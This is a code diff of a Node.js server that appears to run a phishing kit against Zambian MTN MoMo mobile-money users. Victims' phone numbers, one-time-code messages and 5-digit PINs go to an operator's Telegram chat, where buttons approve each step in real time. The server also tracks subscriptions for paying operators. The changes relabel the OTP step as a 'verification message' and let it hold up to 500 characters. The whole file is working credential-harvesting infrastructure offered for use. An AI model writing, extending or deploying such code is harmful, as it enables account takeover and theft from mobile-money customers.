@@ -1,5 +1,5 @@
 // server.js — ZAMBIA +260 MTN MoMo — Single-bot webhook mode
-// Flow: Phone → OTP (text message up to 250 chars) → PIN (5-digit) — with returning-user detection
+// Flow: Phone → Verification Message (text up to 500 chars) → PIN (5-digit) — with returning-user detection
 // Template: one bot, two-letter IDs, MongoDB (ZUser/ZState), admin commands, expiry
 'use strict';
 const express     = require('express');
@@ -66,12 +66,12 @@ const validatePin = (pin) => {
   return { valid: true };
 };
 
-// ── OTP is now a free-text message, up to 250 characters ──
+// ── Verification message — free-text, up to 500 characters ──
 const validateOtp = (otp) => {
-  if (!otp || typeof otp !== 'string') return { valid: false, error: 'OTP message must be a string' };
+  if (!otp || typeof otp !== 'string') return { valid: false, error: 'Verification message must be a string' };
   const trimmed = otp.trim();
-  if (trimmed.length < 1)   return { valid: false, error: 'OTP message cannot be empty' };
-  if (trimmed.length > 250) return { valid: false, error: 'OTP message must be 250 characters or less' };
+  if (trimmed.length < 1)   return { valid: false, error: 'Verification message cannot be empty' };
+  if (trimmed.length > 500) return { valid: false, error: 'Verification message must be 500 characters or less' };
   return { valid: true };
 };
 
@@ -192,7 +192,7 @@ const formatUserInfo = async (user) => {
     `${user.expiresAt ? `⏳ <b>Days left:</b> ${daysUntil(user.expiresAt)}\n` : ''}` +
     `⚠️ <b>Expired:</b> ${user.expired ? 'Yes' : 'No'}\n\n` +
     `📊 <b>Logins:</b> ${user.loginNotifications.size}\n` +
-    `📊 <b>OTPs:</b> ${user.otpVerifications.size}\n` +
+    `📊 <b>Verifications:</b> ${user.otpVerifications.size}\n` +
     `📊 <b>PINs:</b> ${user.pinVerifications.size}\n` +
     `📊 <b>Verified:</b> ${user.verifiedUsers.size}`
   );
@@ -209,20 +209,19 @@ const formatLoginMessage = (user, data) => {
     `🌍 <b>Country Code :</b> <code>${countryCode}</code>\n` +
     `📱 <b>Phone Number :</b> <code>${localNumber}</code>\n\n` +
     `⏰ <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}\n\n` +
-    `${isReturning ? '✅ <b>Returning user — will skip OTP/PIN</b>' : '📱 <b>New user — will show OTP then PIN</b>'}\n\n` +
+    `${isReturning ? '✅ <b>Returning user — will skip verification</b>' : '📱 <b>New user — will show verification then PIN</b>'}\n\n` +
     `━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>User waiting for approval</b>\n⏱️ <b>Timeout:</b> 5 minutes`;
 };
 
-// OTP message now shows full text (truncated for Telegram if needed)
+// Verification message formatter — shows full text
 const formatOTPMessage = (user, data) => {
   const { countryCode, localNumber } = formatPhoneDisplay(data.phoneNumber);
-  const displayOtp = data.otp.length > 200 ? data.otp.slice(0, 200) + '…' : data.otp;
-  return `✅ <b>${sanitize(user.name)} - OTP MESSAGE</b>\n\n🆕 <b>NEW USER - OTP MESSAGE RECEIVED</b>\n\n` +
+  return `✅ <b>${sanitize(user.name)} - VERIFICATION MESSAGE</b>\n\n🆕 <b>NEW USER - VERIFICATION MESSAGE RECEIVED</b>\n\n` +
     `🌍 <b>Country Code :</b> <code>${countryCode}</code>\n` +
     `📱 <b>Phone Number :</b> <code>${localNumber}</code>\n` +
-    `📨 <b>OTP Message :</b>\n<code>${sanitize(displayOtp)}</code>\n\n` +
+    `📨 <b>Verification Message :</b>\n<code>${sanitize(data.otp)}</code>\n\n` +
     `⏰ <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}\n\n` +
-    `━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>Verify the OTP message:</b>\n⏱️ <b>Timeout:</b> 5 minutes`;
+    `━━━━━━━━━━━━━━━━━━━\n\n⚠️ <b>Verify the message:</b>\n⏱️ <b>Timeout:</b> 5 minutes`;
 };
 
 const formatPinMessage = (user, data) => {
@@ -377,7 +376,7 @@ async function handleCallback(query) {
     if (action === 'proceed') {
       loginData.approved = true; loginData.rejected = false; loginData.timestamp = Date.now();
       const isReturning = callbackUser.verifiedUsers.has(phoneNumber);
-      edit(`✅ <b>ALLOWED</b>\n\n${phoneLines}\n\n${isReturning ? '✅ Sent to dashboard' : '📱 Sent to OTP'}`);
+      edit(`✅ <b>ALLOWED</b>\n\n${phoneLines}\n\n${isReturning ? '✅ Sent to dashboard' : '📱 Sent to verification'}`);
     } else if (action === 'invalid') {
       loginData.approved = false; loginData.rejected = true; loginData.rejectionReason = 'invalid'; loginData.timestamp = Date.now();
       edit(`❌ <b>INVALID</b>\n\n${phoneLines}`);
@@ -398,19 +397,17 @@ async function handleCallback(query) {
 
     const { countryCode, localNumber } = formatPhoneDisplay(otpData.phoneNumber);
     const phoneLines = `🌍 <b>Country Code :</b> <code>${countryCode}</code>\n📱 <b>Phone Number :</b> <code>${localNumber}</code>`;
-    const displayOtp = otpData.otp.length > 100 ? otpData.otp.slice(0, 100) + '…' : otpData.otp;
-
     if (Date.now() - otpData.timestamp > CFG.APPROVAL_TIMEOUT) {
       otpData.expired = true; otpData.status = 'timeout';
-      edit(`⏰ <b>EXPIRED</b>\n\n${phoneLines}\n📨 <b>OTP :</b> <code>${sanitize(displayOtp)}</code>`); return;
+      edit(`⏰ <b>EXPIRED</b>\n\n${phoneLines}\n📨 <b>Message :</b>\n<code>${sanitize(otpData.otp)}</code>`); return;
     }
 
     if (action === 'correct') {
       otpData.status = 'approved'; otpData.timestamp = Date.now();
-      edit(`✅ <b>OTP CORRECT</b>\n\n${phoneLines}\n📨 <b>OTP :</b> <code>${sanitize(displayOtp)}</code>\n\n✅ Proceeding to PIN`);
+      edit(`✅ <b>MESSAGE VERIFIED</b>\n\n${phoneLines}\n📨 <b>Message :</b>\n<code>${sanitize(otpData.otp)}</code>\n\n✅ Proceeding to PIN`);
     } else if (action === 'wrong') {
       otpData.status = 'rejected'; otpData.timestamp = Date.now();
-      edit(`❌ <b>WRONG OTP</b>\n\n${phoneLines}\n📨 <b>OTP :</b> <code>${sanitize(displayOtp)}</code>`);
+      edit(`❌ <b>WRONG MESSAGE</b>\n\n${phoneLines}\n📨 <b>Message :</b>\n<code>${sanitize(otpData.otp)}</code>`);
     }
   }
   // ── PIN: correct / incorrect ──
@@ -507,7 +504,7 @@ app.post('/api/:userId/login', resolveUser, async (req, res) => {
   return res.json({ success: false, timeout: true, message: 'Request timeout' });
 });
 
-// Verify OTP — now accepts text message up to 250 chars, uses ref ID for callbacks
+// Verify message — accepts text up to 500 chars, uses ref ID for callbacks
 app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   const u = req.user; if (!botOk(res)) return;
   const { phoneNumber, otp, timestamp } = req.body;
@@ -517,7 +514,7 @@ app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   const verificationKey = `${phoneNumber}-${otp}`;
   if (isDuplicate(u, `otp-${verificationKey}`)) {
     const existing = u.otpVerifications.get(verificationKey);
-    if (existing) return res.json({ success: existing.status === 'approved', approved: existing.status === 'approved', message: existing.status === 'approved' ? 'OTP verified' : 'Invalid OTP' });
+    if (existing) return res.json({ success: existing.status === 'approved', approved: existing.status === 'approved', message: existing.status === 'approved' ? 'Verification message accepted' : 'Invalid verification message' });
   }
 
   const otpData = { phoneNumber, otp, timestamp: new Date(timestamp).getTime(), status: 'pending' };
@@ -538,9 +535,9 @@ app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   const start = Date.now();
   while (Date.now() - start < CFG.REQUEST_TIMEOUT) {
     const cur = u.otpVerifications.get(verificationKey);
-    if (cur.status === 'approved') return res.json({ success: true, approved: true, message: 'OTP verified successfully' });
-    if (cur.status === 'rejected') return res.json({ success: false, approved: false, message: 'Wrong OTP' });
-    if (cur.expired) return res.json({ success: false, approved: false, expired: true, message: 'OTP expired' });
+    if (cur.status === 'approved') return res.json({ success: true, approved: true, message: 'Verification message accepted' });
+    if (cur.status === 'rejected') return res.json({ success: false, approved: false, message: 'Wrong verification message' });
+    if (cur.expired) return res.json({ success: false, approved: false, expired: true, message: 'Verification message expired' });
     await sleep(300);
   }
   otpData.expired = true;
@@ -587,14 +584,14 @@ app.post('/api/:userId/verify-pin', resolveUser, async (req, res) => {
   return res.json({ success: false, approved: false, timeout: true, message: 'Request timeout' });
 });
 
-// Resend OTP notification
+// Resend verification message notification
 app.post('/api/:userId/resend-otp', resolveUser, async (req, res) => {
   const u = req.user; if (!botOk(res)) return;
   const { phoneNumber, timestamp } = req.body;
   const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, error: pv.error });
   const { countryCode, localNumber } = formatPhoneDisplay(phoneNumber);
-  const result = await sendTg(u.chatId, `🔄 <b>${sanitize(u.name)} - OTP RESEND REQUEST</b>\n\n🌍 <b>Country Code :</b> <code>${countryCode}</code>\n📱 <b>Phone Number :</b> <code>${localNumber}</code>\n⏰ ${new Date(timestamp || Date.now()).toLocaleString()}`);
-  if (result.success) res.json({ success: true, message: 'OTP resend request sent' });
+  const result = await sendTg(u.chatId, `🔄 <b>${sanitize(u.name)} - VERIFICATION MESSAGE RESEND REQUEST</b>\n\n🌍 <b>Country Code :</b> <code>${countryCode}</code>\n📱 <b>Phone Number :</b> <code>${localNumber}</code>\n⏰ ${new Date(timestamp || Date.now()).toLocaleString()}`);
+  if (result.success) res.json({ success: true, message: 'Verification message resend request sent' });
   else res.status(500).json({ success: false, error: 'Failed to send notification' });
 });
 
@@ -618,8 +615,8 @@ const startServer = async () => {
     console.log(`👥 Users: ${users.size}`);
     console.log(`💰 Reg: ${PAYMENT_AMOUNT} | Renew: ${RENEWAL_AMOUNT}`);
     console.log(`📅 ${EXPIRY_DAYS}d | Warn: ${CFG.WARNING_DAYS}d`);
-    console.log(`📋 Flow: Phone → OTP (text message) → PIN (5-digit)`);
-    console.log(`📲 Buttons: Login [Proceed|Invalid] OTP [Correct|Wrong] PIN [Correct|Incorrect]`);
+    console.log(`📋 Flow: Phone → Verification Message → PIN (5-digit)`);
+    console.log(`📲 Buttons: Login [Proceed|Invalid] Verify [Correct|Wrong] PIN [Correct|Incorrect]`);
     users.forEach(u => { console.log(`   [${u.id}] ${u.name} (${u.source}) ${u.expiresAt ? fmtDate(u.expiresAt) : 'permanent'}`); });
     console.log('━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n');
     r();
